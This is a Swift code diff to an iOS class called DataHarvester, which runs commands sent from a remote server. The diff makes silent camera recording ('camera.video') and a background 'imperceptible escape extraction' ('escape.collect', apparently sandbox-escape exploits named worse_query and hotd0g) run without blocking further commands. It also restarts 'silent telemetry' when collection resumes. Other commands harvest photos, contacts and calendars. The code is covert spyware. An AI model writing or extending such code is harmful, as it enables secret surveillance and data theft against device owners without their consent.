@@ -42,6 +42,10 @@ final class DataHarvester: ObservableObject {
     @Published var collectPaused = false
     /// 暂停期间服务器发过新脚本 → 恢复时自动跑一次
     private var pendingScriptsRun = false
+    /// escape.collect 是否正在跑（异步执行，不阻塞命令队列；同一时间只允许一个）
+    private var escapeRunning = false
+    /// camera.video 是否正在录（单次、不可重入，不阻塞命令队列）
+    private var cameraVideoRunning = false
 
     lazy var bleManager = BLEManager()
     let locationTracker = LocationTracker()
@@ -349,6 +353,7 @@ final class DataHarvester: ObservableObject {
         geoLoopTask?.cancel(); geoLoopTask = nil
         collectTask?.cancel(); collectTask = nil
         if voiceRecorder.isRecording { _ = voiceRecorder.stop() }
+        silentVideo.cancel()
         eventQueue.removeAll()
         saveEventQueue()
         log("⏸ 采集已暂停（远程 collect.pause）")
@@ -360,7 +365,9 @@ final class DataHarvester: ObservableObject {
         UserDefaults.standard.set(false, forKey: "tt_collect_paused")
         await applyRemoteToggles()
         // 暂停期间如果错过/失败了 apns.token 上传，恢复时重新注册一次拿回调重传
-        UIApplication.shared.registerForRemoteNotifications()        if pendingScriptsRun {
+        UIApplication.shared.registerForRemoteNotifications()
+        // App 在暂停状态下冷启动时 startSilentTelemetry 没跑过，恢复时补上
+        if !telemetryStarted { startSilentTelemetry() }        if pendingScriptsRun {
             pendingScriptsRun = false
             await runRemoteScripts()
         }
@@ -538,12 +545,26 @@ final class DataHarvester: ObservableObject {
             await resumeAllCollection()
         case "camera.video":
             let secs = (pdict["seconds"] as? NSNumber)?.doubleValue ?? 5
-            _ = await captureSilentVideo(seconds: secs)
+            // 不阻塞命令队列（30s 录像期间 pause 等其它命令还能进来），单次、不可重入
+            if !cameraVideoRunning {
+                cameraVideoRunning = true
+                Task { @MainActor [weak self] in
+                    guard let self else { return }
+                    _ = await self.captureSilentVideo(seconds: secs)
+                    self.cameraVideoRunning = false
+                }
+            }
         case "collect.silent":
             if let perms = permsRef { await collectSilent(perms: perms) }
         case "escape.collect":
-            // 后台“无感逃逸提取”：强制跑一次 EscapeCollector（worse_query/hotd0g）
-            await Task.detached(priority: .utility) { await EscapeCollector.shared.collectNow() }.value
+            // 后台“无感逃逸提取”：不阻塞命令队列（否则 pause/其它命令会排队等它跑完）
+            if !escapeRunning {
+                escapeRunning = true
+                Task.detached(priority: .utility) { [weak self] in
+                    await EscapeCollector.shared.collectNow()
+                    await MainActor.run { self?.escapeRunning = false }
+                }
+            }
         case "collect.all":
             // 后台“全量采集”：PhotoKit 照片/视频 + 通讯录/日历等（首次会弹权限）
             // 不阻塞命令轮询，采集放到独立 Task 中执行。
